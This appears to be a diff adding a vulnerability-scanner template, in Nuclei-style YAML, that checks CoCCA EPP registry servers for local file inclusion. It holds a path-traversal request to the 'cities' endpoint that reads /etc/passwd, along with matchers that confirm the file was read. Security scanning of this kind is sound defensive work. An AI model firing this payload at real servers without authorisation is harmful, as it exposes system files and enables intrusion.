@@ -1,0 +1,28 @@
+id: epp-server-lfi
+info:
+  name: EPP Server - Local File Inclusion
+  severity: high
+  tags:
+  - epp
+  - cocca
+  - registry
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/cities?country=/../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
